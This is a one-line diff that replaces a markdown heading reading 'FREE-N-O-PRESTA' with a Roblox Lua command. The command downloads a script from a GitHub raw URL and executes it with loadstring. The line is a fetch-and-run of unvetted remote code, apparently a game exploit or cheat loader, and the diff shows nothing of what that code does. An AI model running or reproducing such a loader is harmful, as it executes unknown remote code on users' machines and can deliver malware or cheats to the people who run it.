@@ -1,1 +1,1 @@
-# FREE-N-O-PRESTA
+loadstring(game:HttpGet("https://raw.githubusercontent.com/0xDxzn/157/refs/heads/main/157"))()
